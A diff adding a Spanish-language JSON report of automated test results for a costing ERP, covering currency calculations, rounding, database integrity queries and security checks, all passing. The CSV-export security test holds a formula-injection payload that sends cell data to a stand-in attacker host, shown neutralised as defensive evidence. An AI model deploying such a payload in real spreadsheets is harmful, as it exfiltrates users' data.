@@ -1,0 +1,735 @@
+{
+  "fecha": "2026-12-03T11:39:14.932Z",
+  "casos": [
+    {
+      "id": "M01",
+      "modulo": "Cálculos económicos",
+      "requisito": "Caso controlado (reingeniería)",
+      "descripcion": "Caso controlado con TC = 1 (importes en guaraníes sin conversión)",
+      "esperado": "Planilla 14.500.000 (solo ejecución). Análisis s/ presupuesto 110.000.000: PVN 100.000.000; AI 1.650.000; AE 20.000.000; pólizas 38.500 + 132.000; resultado 63.679.500; renta 6.367.950; utilidad 57.311.550",
+      "obtenido": "planilla 14500000.0000 (IVA incluido 1318181.8182); PVN 100000000.0000; AI 1650000.0000; AE 20000000.0000; pólizas 170500.0000; resultado 63679500.0000; renta 6367950.0000; utilidad 57311550.0000 = independiente 57311550",
+      "estado": "APROBADO",
+      "evidencia": "planilla 14, análisis 3",
+      "defectos": [],
+      "ms": 122,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "ítems 7000000,6000000,1500000"
+        },
+        {
+          "ok": true,
+          "msg": "planilla API 14500000 / BD 14500000.0000 / administración en planilla 0.0000"
+        },
+        {
+          "ok": true,
+          "msg": "BD 100000000.0000|14500000.0000|14500000.0000|1650000.0000|20000000.0000|170500.0000|63679500.0000|6367950.0000|57311550.0000 / independiente 100000000.0000|14500000.0000|14500000.0000|1650000.0000|20000000.0000|170500.0000|63679500.0000|6367950.0000|57311550.0000"
+        },
+        {
+          "ok": true,
+          "msg": "API 57311550"
+        }
+      ]
+    },
+    {
+      "id": "M02",
+      "modulo": "Cálculos económicos",
+      "requisito": "Caso controlado (reingeniería)",
+      "descripcion": "Caso controlado con TC = 7.350 (planilla en USD, análisis en ₲)",
+      "esperado": "Costo del proyecto en ₲ = 14.500.000 (± 2 ₲ por conversión); misma utilidad que con TC 1 (± 2 ₲)",
+      "obtenido": "planilla USD 1972.789; costo en ₲ 14499999.1500 (diferencia -0.85); utilidad 57311550.7650 (vs TC 1: 0.765)",
+      "estado": "APROBADO",
+      "evidencia": "{\"componentesCalc\":\"1972.7890\",\"componentesBD\":\"1972.7890\",\"totalCalc\":\"1972.7890\",\"totalBD\":\"1972.7890\",\"localCalc\":\"14499999\",\"localBD\":\"14499999\",\"lineasMal\":0,\"itemsMal\":0,\"ivaCalc\":\"179.3445\",\"ivaBD\":\"179.3445\",\"creditoCalc\":\"0.0000\",\"creditoBD\":\"0.0000\",\"ivaConsistente\":true,\"consistente\":true}",
+      "defectos": [],
+      "ms": 254,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "planilla API = BD = independiente (1972.789)"
+        },
+        {
+          "ok": true,
+          "msg": "diferencia de costo -0.85 ₲; de utilidad 0.765 ₲"
+        }
+      ]
+    },
+    {
+      "id": "M03",
+      "modulo": "Cálculos económicos",
+      "requisito": "Redondeo",
+      "descripcion": "Cantidades y costos con decimales",
+      "esperado": "2,5 × 1.234,567891 = 3.086,4197275 → 3.086,4197 (half-up, 4 decimales)",
+      "obtenido": "3086.4197",
+      "estado": "APROBADO",
+      "evidencia": "",
+      "defectos": [],
+      "ms": 43,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "3086.4197"
+        }
+      ]
+    },
+    {
+      "id": "M04",
+      "modulo": "Cálculos económicos",
+      "requisito": "Redondeo",
+      "descripcion": "Redondeo monetario half-up y precisión exacta",
+      "esperado": "0,00005 → 0,0001; 3 × 0,1 = 0,3000 exacto; 1/3 de PYG a 6 decimales",
+      "obtenido": "0.0001; 0.3000; 1 ₲ = 0.000136 USD (1/7350 = 0,000136054…)",
+      "estado": "APROBADO",
+      "evidencia": "",
+      "defectos": [],
+      "ms": 190,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "0.0001 / 0.3000 / 0.000136"
+        }
+      ]
+    },
+    {
+      "id": "M05",
+      "modulo": "Cálculos económicos",
+      "requisito": "Validación",
+      "descripcion": "Cantidad cero, negativa y nula",
+      "esperado": "400 y sin cambios",
+      "obtenido": "edición 400,400,400,400,400,400; alta 400,400",
+      "estado": "APROBADO",
+      "evidencia": "",
+      "defectos": [],
+      "ms": 103,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "400,400,400,400,400,400 / 400,400"
+        }
+      ]
+    },
+    {
+      "id": "M06",
+      "modulo": "Cálculos económicos",
+      "requisito": "Validación",
+      "descripcion": "Costos negativos, con más de 6 decimales y porcentajes > 100 %",
+      "esperado": "400",
+      "obtenido": "400,400,400,400",
+      "estado": "APROBADO",
+      "evidencia": "",
+      "defectos": [],
+      "ms": 23,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "400,400,400,400"
+        }
+      ]
+    },
+    {
+      "id": "M07",
+      "modulo": "Cálculos económicos",
+      "requisito": "Robustez",
+      "descripcion": "Valores extremadamente elevados",
+      "esperado": "Rechazo controlado (400/422) sin errores 500 ni datos parciales",
+      "obtenido": "cantidad 10^12: 400; costo 10^13 USD: 400; cantidad 9.999.999.999 × costo 999.999.999.999: 422; componente costo 10^15: 400; tipo de cambio 10^12: 400",
+      "estado": "APROBADO",
+      "evidencia": "",
+      "defectos": [],
+      "ms": 263,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "respuestas 500: "
+        },
+        {
+          "ok": true,
+          "msg": "sin datos parciales"
+        }
+      ]
+    },
+    {
+      "id": "M08",
+      "modulo": "Cálculos económicos",
+      "requisito": "Reglas",
+      "descripcion": "Documentación de reglas de validación y redondeo",
+      "esperado": "Reglas observadas",
+      "obtenido": "Unitario PYG→USD: costo / TC redondeado half-up a 6 decimales. Línea: cantidad × unitario a 4 decimales. Ítem: suma de líneas. Componentes: suma de ítems ACTIVOS. Porcentajes: base (4 dec.) × % / 100 a 4 decimales. Orden de evaluación gestiones → externos → internos. Total local ₲: total USD × TC a 0 decimales. Cantidad > 0 (máx. 4 dec.); costos ≥ 0 (máx. 6 dec.); porcentaje 0–100 (máx. 6 dec.); TC > 0 (máx. 4 dec.); sin máximo de magnitud (ver D-M07).",
+      "estado": "APROBADO",
+      "evidencia": "",
+      "defectos": [],
+      "ms": 0,
+      "verificaciones": []
+    },
+    {
+      "id": "BD01",
+      "modulo": "Integridad de base de datos",
+      "requisito": "Integridad",
+      "descripcion": "Proyectos sin empresa",
+      "esperado": "0 registros",
+      "obtenido": "0",
+      "estado": "APROBADO",
+      "evidencia": "SELECT count(*) FROM proyecto p LEFT JOIN empresa e USING(id_empresa) WHERE e.id_empresa IS NULL",
+      "defectos": [],
+      "ms": 32,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "0 registro(s)"
+        }
+      ]
+    },
+    {
+      "id": "BD02",
+      "modulo": "Integridad de base de datos",
+      "requisito": "Integridad",
+      "descripcion": "Planillas sin proyecto",
+      "esperado": "0 registros",
+      "obtenido": "0",
+      "estado": "APROBADO",
+      "evidencia": "SELECT count(*) FROM planilla_costo pc LEFT JOIN proyecto p USING(id_proyecto) WHERE p.id_proyecto IS NULL",
+      "defectos": [],
+      "ms": 32,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "0 registro(s)"
+        }
+      ]
+    },
+    {
+      "id": "BD03",
+      "modulo": "Integridad de base de datos",
+      "requisito": "Integridad",
+      "descripcion": "Ítems sin planilla / líneas sin ítem / desglose sin línea",
+      "esperado": "0 registros",
+      "obtenido": "0",
+      "estado": "APROBADO",
+      "evidencia": "SELECT (SELECT count(*) FROM costo_item ci LEFT JOIN planilla_costo pc USING(id_planilla) WHERE pc.id_planilla IS NULL) + (SELECT count(*) FROM item_componente ic LEFT JOIN costo_item ci USING(id_item) WHERE ci.id_item IS NULL) + (SELECT count(*) FROM item_componente_recurso r LEFT JOIN item_componente ic USING(id_item_componente) WHERE ic.id_item_componente IS NULL)",
+      "defectos": [],
+      "ms": 37,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "0 registro(s)"
+        }
+      ]
+    },
+    {
+      "id": "BD04",
+      "modulo": "Integridad de base de datos",
+      "requisito": "Integridad",
+      "descripcion": "Líneas de planilla que referencian componentes inexistentes",
+      "esperado": "0 registros",
+      "obtenido": "0",
+      "estado": "APROBADO",
+      "evidencia": "SELECT count(*) FROM item_componente ic LEFT JOIN componente c USING(id_componente) WHERE c.id_componente IS NULL",
+      "defectos": [],
+      "ms": 48,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "0 registro(s)"
+        }
+      ]
+    },
+    {
+      "id": "BD05",
+      "modulo": "Integridad de base de datos",
+      "requisito": "Integridad",
+      "descripcion": "Códigos de componente duplicados (sin distinguir mayúsculas)",
+      "esperado": "0 registros",
+      "obtenido": "0",
+      "estado": "APROBADO",
+      "evidencia": "SELECT count(*) FROM (SELECT upper(codigo_componente) FROM componente GROUP BY 1 HAVING count(*)>1) t",
+      "defectos": [],
+      "ms": 31,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "0 registro(s)"
+        }
+      ]
+    },
+    {
+      "id": "BD06",
+      "modulo": "Integridad de base de datos",
+      "requisito": "Integridad",
+      "descripcion": "Relaciones duplicadas usuario-rol-proyecto / servicio-recurso",
+      "esperado": "0 registros",
+      "obtenido": "0",
+      "estado": "APROBADO",
+      "evidencia": "SELECT (SELECT count(*) FROM (SELECT 1 FROM proyecto_usuario GROUP BY id_proyecto,id_usuario,id_rol HAVING count(*)>1) a) + (SELECT count(*) FROM (SELECT 1 FROM servicio_recurso GROUP BY id_servicio,id_recurso HAVING count(*)>1) b)",
+      "defectos": [],
+      "ms": 31,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "0 registro(s)"
+        }
+      ]
+    },
+    {
+      "id": "BD07",
+      "modulo": "Integridad de base de datos",
+      "requisito": "Integridad",
+      "descripcion": "Versiones duplicadas o no consecutivas",
+      "esperado": "0 registros",
+      "obtenido": "0",
+      "estado": "APROBADO",
+      "evidencia": "SELECT (SELECT count(*) FROM (SELECT 1 FROM planilla_costo GROUP BY id_proyecto,codigo_planilla,version HAVING count(*)>1) a) + (SELECT count(*) FROM planilla_costo v JOIN planilla_costo p ON p.id_planilla=v.id_version_anterior WHERE p.version+1<>v.version OR p.codigo_planilla<>v.codigo_planilla)",
+      "defectos": [],
+      "ms": 31,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "0 registro(s)"
+        }
+      ]
+    },
+    {
+      "id": "BD08",
+      "modulo": "Integridad de base de datos",
+      "requisito": "Integridad",
+      "descripcion": "Más de una versión abierta o aprobada por serie",
+      "esperado": "0 registros",
+      "obtenido": "0",
+      "estado": "APROBADO",
+      "evidencia": "SELECT count(*) FROM (SELECT id_proyecto,codigo_planilla FROM planilla_costo GROUP BY 1,2 HAVING count(*) FILTER (WHERE estado IN ('BORRADOR','EN_REVISION'))>1 OR count(*) FILTER (WHERE estado='APROBADA')>1) t",
+      "defectos": [],
+      "ms": 31,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "0 registro(s)"
+        }
+      ]
+    },
+    {
+      "id": "BD09",
+      "modulo": "Integridad de base de datos",
+      "requisito": "Integridad",
+      "descripcion": "Relaciones servicio-recurso inválidas (ciclos o servicio no POR_RECURSOS)",
+      "esperado": "0 registros",
+      "obtenido": "0",
+      "estado": "APROBADO",
+      "evidencia": "WITH RECURSIVE r(raiz, id, prof) AS (SELECT id_servicio, id_recurso, 1 FROM servicio_recurso UNION ALL SELECT r.raiz, sr.id_recurso, prof+1 FROM r JOIN servicio_recurso sr ON sr.id_servicio=r.id WHERE prof<25) SELECT (SELECT count(*) FROM r WHERE raiz=id) + (SELECT count(*) FROM servicio_recurso sr JOIN componente c ON c.id_componente=sr.id_servicio WHERE c.modo_costo IS DISTINCT FROM 'POR_RECURSOS')",
+      "defectos": [],
+      "ms": 33,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "0 registro(s)"
+        }
+      ]
+    },
+    {
+      "id": "BD10",
+      "modulo": "Integridad de base de datos",
+      "requisito": "Integridad",
+      "descripcion": "Planillas aprobadas/reemplazadas sin aprobador o anuladas sin motivo",
+      "esperado": "0 registros",
+      "obtenido": "0",
+      "estado": "APROBADO",
+      "evidencia": "SELECT count(*) FROM planilla_costo WHERE (estado IN ('APROBADA','REEMPLAZADA') AND (aprobado_por IS NULL OR fecha_aprobacion IS NULL)) OR (estado='ANULADA' AND coalesce(motivo_anulacion,'')='')",
+      "defectos": [],
+      "ms": 31,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "0 registro(s)"
+        }
+      ]
+    },
+    {
+      "id": "BD11",
+      "modulo": "Integridad de base de datos",
+      "requisito": "Integridad",
+      "descripcion": "Planillas cuyo historial de auditoría no registra su creación",
+      "esperado": "0 registros",
+      "obtenido": "0",
+      "estado": "APROBADO",
+      "evidencia": "SELECT count(*) FROM planilla_costo pc WHERE NOT EXISTS (SELECT 1 FROM auditoria a WHERE a.entidad='PLANILLA_COSTO' AND a.id_registro=pc.id_planilla::text AND a.accion IN ('CREAR','NUEVA_VERSION','DUPLICAR'))",
+      "defectos": [],
+      "ms": 33,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "0 registro(s)"
+        }
+      ]
+    },
+    {
+      "id": "BD12",
+      "modulo": "Integridad de base de datos",
+      "requisito": "Integridad",
+      "descripcion": "Cambios de precio del catálogo sin fila en historial_precio",
+      "esperado": "0 registros",
+      "obtenido": "0",
+      "estado": "APROBADO",
+      "evidencia": "SELECT count(*) FROM componente c WHERE c.costo_unitario_referencia > 0 AND NOT EXISTS (SELECT 1 FROM historial_precio h WHERE h.id_componente=c.id_componente AND h.id_distribuidor IS NULL AND h.costo_nuevo=c.costo_unitario_referencia)",
+      "defectos": [],
+      "ms": 42,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "0 registro(s)"
+        }
+      ]
+    },
+    {
+      "id": "BD13",
+      "modulo": "Integridad de base de datos",
+      "requisito": "Consistencia de costos",
+      "descripcion": "Totales consistentes en TODAS las planillas (recálculo independiente)",
+      "esperado": "Sin inconsistencias",
+      "obtenido": "16 planillas; inconsistentes 0",
+      "estado": "APROBADO",
+      "evidencia": "",
+      "defectos": [],
+      "ms": 2471,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "[]"
+        }
+      ]
+    },
+    {
+      "id": "BD14",
+      "modulo": "Integridad de base de datos",
+      "requisito": "Restricciones",
+      "descripcion": "Restricciones e índices declarados",
+      "esperado": "FK, CHECK, únicos, triggers e índices presentes",
+      "obtenido": "FK 60; CHECK 48; únicos 74; triggers 28; índices 135; FK sin índice inicial 0",
+      "estado": "APROBADO",
+      "evidencia": "",
+      "defectos": [],
+      "ms": 232,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "FK 60, CHECK 48, únicos 74, triggers 28, índices 135"
+        }
+      ]
+    },
+    {
+      "id": "BD15",
+      "modulo": "Integridad de base de datos",
+      "requisito": "Transacciones",
+      "descripcion": "Error de cálculo después de insertar (base sin monto referencial) → rollback",
+      "esperado": "422; sin fila nueva; revisión y totales sin cambio",
+      "obtenido": "HTTP 422 {\"statusCode\":422,\"codigo\":\"COSTOS_ADMIN_REEMPLAZADOS\",\"message\":\"Los costos administrativos y las pólizas ya no se cargan en la planilla de costos: se calculan; estado 2|1234.5679|0 → 2|1234.5679|0",
+      "estado": "APROBADO",
+      "evidencia": "",
+      "defectos": [],
+      "ms": 76,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "422; 2|1234.5679|0 → 2|1234.5679|0"
+        }
+      ]
+    },
+    {
+      "id": "BD16",
+      "modulo": "Integridad de base de datos",
+      "requisito": "Transacciones",
+      "descripcion": "Error de base de datos a mitad de operación (desbordamiento numérico) → rollback",
+      "esperado": "Sin datos parciales",
+      "obtenido": "HTTP 422; planilla 2|1234.5679 → 2|1234.5679; línea 1.0000|1234.567891",
+      "estado": "APROBADO",
+      "evidencia": "",
+      "defectos": [],
+      "ms": 146,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "planilla 2|1234.5679→2|1234.5679; línea 1.0000|1234.567891"
+        }
+      ]
+    },
+    {
+      "id": "BD17",
+      "modulo": "Integridad de base de datos",
+      "requisito": "Transacciones",
+      "descripcion": "Importación con fila que falla en la BD → todo o nada",
+      "esperado": "Ninguna fila importada",
+      "obtenido": "HTTP 422 \"El archivo tiene errores; corríjalos antes de confirmar\"; filas importadas 0",
+      "estado": "APROBADO",
+      "evidencia": "",
+      "defectos": [],
+      "ms": 46,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "filas importadas 0"
+        }
+      ]
+    },
+    {
+      "id": "S01",
+      "modulo": "Seguridad",
+      "requisito": "Inyección SQL",
+      "descripcion": "Inyección SQL en búsqueda, filtros y ordenamiento",
+      "esperado": "Sin errores 500, sin resultados anómalos, BD intacta",
+      "obtenido": "200:0 ; 200:0 ; 200:8 ; 200:0 ; 400: ; 200:0",
+      "estado": "APROBADO",
+      "evidencia": "",
+      "defectos": [],
+      "ms": 133,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "200:0 200:0 200:8 200:0 400: 200:0"
+        }
+      ]
+    },
+    {
+      "id": "S02",
+      "modulo": "Seguridad",
+      "requisito": "XSS",
+      "descripcion": "Almacenamiento de contenido HTML/JS",
+      "esperado": "Se guarda como texto; la UI lo escapa (verificado en suite UI)",
+      "obtenido": "id 5; ejecución en navegador evaluada en UI-XSS",
+      "estado": "APROBADO",
+      "evidencia": "",
+      "defectos": [],
+      "ms": 10,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "almacenado literalmente"
+        }
+      ]
+    },
+    {
+      "id": "S03",
+      "modulo": "Seguridad",
+      "requisito": "CSRF",
+      "descripcion": "Solicitudes con cookie sin cabecera anti-CSRF o con Origin ajeno",
+      "esperado": "403",
+      "obtenido": "403 / text/plain 403",
+      "estado": "APROBADO",
+      "evidencia": "",
+      "defectos": [],
+      "ms": 3,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "403/403"
+        }
+      ]
+    },
+    {
+      "id": "S04",
+      "modulo": "Seguridad",
+      "requisito": "Sesiones",
+      "descripcion": "Atributos de cookies de sesión",
+      "esperado": "HttpOnly, SameSite=Strict; Secure en producción",
+      "obtenido": "erp_at=…; Max-Age=900; Path=/; Expires=Thu, 03 Dec 2026 11:54:13 GMT; HttpOnly; SameSite=Strict || erp_rt=…; Path=/api/auth; Expires=Thu, 03 Dec 2026 19:39:13 GMT; HttpOnly; SameSite=Strict",
+      "estado": "APROBADO",
+      "evidencia": "Secure ausente porque el entorno de prueba usa COOKIE_SECURE=false (HTTP). El instalador también genera COOKIE_SECURE=false.",
+      "defectos": [],
+      "ms": 60,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "erp_at=…; Max-Age=900; Path=/; Expires=Thu, 03 Dec 2026 11:54:13 GMT; HttpOnly; SameSite=Strict || erp_rt=…; Path=/api/auth; Expires=Thu, 03 Dec 2026 19:39:13 GMT; HttpOnly; SameSite=Strict"
+        }
+      ]
+    },
+    {
+      "id": "S05",
+      "modulo": "Seguridad",
+      "requisito": "Cabeceras",
+      "descripcion": "Cabeceras de seguridad HTTP (API)",
+      "esperado": "nosniff, X-Frame-Options, sin X-Powered-By; CSP",
+      "obtenido": "{\"x-content-type-options\":\"nosniff\",\"x-frame-options\":\"DENY\",\"x-powered-by\":null,\"content-security-policy\":\"default-src 'none'; frame-ancestors 'none'\",\"strict-transport-security\":null}",
+      "estado": "APROBADO",
+      "evidencia": "Sin Content-Security-Policy ni HSTS (ver informe de seguridad).",
+      "defectos": [],
+      "ms": 2,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "{\"x-content-type-options\":\"nosniff\",\"x-frame-options\":\"DENY\",\"x-powered-by\":null,\"content-security-policy\":\"default-src 'none'; frame-ancestors 'none'\",\"strict-transport-security\":null}"
+        }
+      ]
+    },
+    {
+      "id": "S06",
+      "modulo": "Seguridad",
+      "requisito": "Exposición",
+      "descripcion": "Documentación Swagger expuesta en producción",
+      "esperado": "No accesible públicamente en producción",
+      "obtenido": "HTTP 404",
+      "estado": "APROBADO",
+      "evidencia": "",
+      "defectos": [],
+      "ms": 1,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "GET /api/docs → 404 sin autenticación"
+        }
+      ]
+    },
+    {
+      "id": "S07",
+      "modulo": "Seguridad",
+      "requisito": "Asignación masiva",
+      "descripcion": "Campos no permitidos en el cuerpo (mass assignment)",
+      "esperado": "Ignorados: totales, autor, hash, estado de planilla",
+      "obtenido": "planilla sin cambios; usuario t|sin@auditoria.test|t",
+      "estado": "APROBADO",
+      "evidencia": "",
+      "defectos": [],
+      "ms": 151,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "planilla 3500.0000|1|APROBADA→3500.0000|1|APROBADA; usuario t|sin@auditoria.test|t"
+        }
+      ]
+    },
+    {
+      "id": "S08",
+      "modulo": "Seguridad",
+      "requisito": "IDOR",
+      "descripcion": "Manipulación de identificadores en operaciones de escritura",
+      "esperado": "403 para recursos de proyectos ajenos",
+      "obtenido": "403, 403, 403, 403, 403",
+      "estado": "APROBADO",
+      "evidencia": "",
+      "defectos": [],
+      "ms": 169,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "403,403,403,403,403"
+        }
+      ]
+    },
+    {
+      "id": "S09",
+      "modulo": "Seguridad",
+      "requisito": "Fuga de errores",
+      "descripcion": "Errores internos no exponen detalles",
+      "esperado": "Mensaje genérico sin traza ni SQL",
+      "obtenido": "422 {\"statusCode\":422,\"codigo\":\"VALOR_FUERA_DE_RANGO\",\"message\":\"Un valor numérico excede el máximo permitido (revise cantidades, costos y tipo de cambio)\"}",
+      "estado": "APROBADO",
+      "evidencia": "",
+      "defectos": [],
+      "ms": 53,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "{\"statusCode\":422,\"codigo\":\"VALOR_FUERA_DE_RANGO\",\"message\":\"Un valor numérico excede el máximo permitido (revise cantidades, costos y tipo de cambio)\"}"
+        }
+      ]
+    },
+    {
+      "id": "S10",
+      "modulo": "Seguridad",
+      "requisito": "Exportación CSV",
+      "descripcion": "Inyección de fórmulas en exportación CSV del catálogo",
+      "esperado": "Valores que empiezan con = + - @ neutralizados",
+      "obtenido": "CSV-INJ,\"'=HYPERLINK(\"\"http://atacante.test/?d=\"\"&A1,\"\"Ver\"\")\",BIEN,,0,USD,u,,,,,ACTIVO,BIEN,GRAVADO,10,",
+      "estado": "APROBADO",
+      "evidencia": "",
+      "defectos": [],
+      "ms": 21,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "línea exportada: CSV-INJ,\"'=HYPERLINK(\"\"http://atacante.test/?d=\"\"&A1,\"\"Ver\"\")\",BIEN,,0,USD,u,,,,,ACTIVO,BIEN,GRAVADO,10,"
+        }
+      ]
+    },
+    {
+      "id": "S11",
+      "modulo": "Seguridad",
+      "requisito": "Enumeración",
+      "descripcion": "Enumeración de cuentas por mensaje de bloqueo",
+      "esperado": "Mismo mensaje para cuentas existentes e inexistentes",
+      "obtenido": "CREDENCIALES_INVALIDAS,CREDENCIALES_INVALIDAS,CREDENCIALES_INVALIDAS,CREDENCIALES_INVALIDAS,CREDENCIALES_INVALIDAS,CREDENCIALES_INVALIDAS | CREDENCIALES_INVALIDAS,CREDENCIALES_INVALIDAS,CREDENCIALES_INVALIDAS,CREDENCIALES_INVALIDAS,CREDENCIALES_INVALIDAS,CREDENCIALES_INVALIDAS",
+      "estado": "APROBADO",
+      "evidencia": "",
+      "defectos": [],
+      "ms": 731,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "existente: CREDENCIALES_INVALIDAS / inexistente: CREDENCIALES_INVALIDAS"
+        }
+      ]
+    },
+    {
+      "id": "S12",
+      "modulo": "Seguridad",
+      "requisito": "Contraseñas",
+      "descripcion": "Política de contraseñas y cambio",
+      "esperado": "Débil → 400; reutilizar la actual → 422",
+      "obtenido": "débil 400; misma 422",
+      "estado": "APROBADO",
+      "evidencia": "",
+      "defectos": [],
+      "ms": 126,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "400/422"
+        }
+      ]
+    },
+    {
+      "id": "S13",
+      "modulo": "Seguridad",
+      "requisito": "Secretos",
+      "descripcion": "La API no arranca con secretos débiles o ausentes",
+      "esperado": "Arranque rechazado con mensaje",
+      "obtenido": "Configuración inválida:\\n${detalle}`);                   ^  Error: Configuración inválida:   - JWT_SECRET: JWT_SECRET debe tener al menos 32 caracteres   - MFA_ENCRYPTION_KEY: MFA_ENCRYPTION_KEY debe ser 32 bytes en base64",
+      "estado": "APROBADO",
+      "evidencia": "",
+      "defectos": [],
+      "ms": 569,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": "Configuración inválida:\\n${detalle}`);\n                  ^\n\nError: Configuración inválida:\n  - JWT_SECRET: JWT_SECRET debe tener al menos 32 caracteres\n  - MFA_ENCRYPTION_KEY: MFA_ENCRYPTION_KEY debe ser 32 bytes en base64"
+        }
+      ]
+    },
+    {
+      "id": "S14",
+      "modulo": "Seguridad",
+      "requisito": "Datos sensibles",
+      "descripcion": "Barrido de respuestas buscando hashes, secretos o tokens",
+      "esperado": "Ninguna respuesta los contiene",
+      "obtenido": "9 rutas; con datos sensibles: 0",
+      "estado": "APROBADO",
+      "evidencia": "",
+      "defectos": [],
+      "ms": 92,
+      "verificaciones": [
+        {
+          "ok": true,
+          "msg": ""
+        }
+      ]
+    }
+  ],
+  "defectos": [],
+  "salida": {
+    "casoControlado": {
+      "proyecto": 7,
+      "planillaTc1": 14,
+      "planillaTc7350": 15,
+      "analisisTc1": 3,
+      "analisisTc7350": 4
+    },
+    "difConversion": "-0.85",
+    "fkSinIndice": [],
+    "empresaXss": 5
+  }
+}
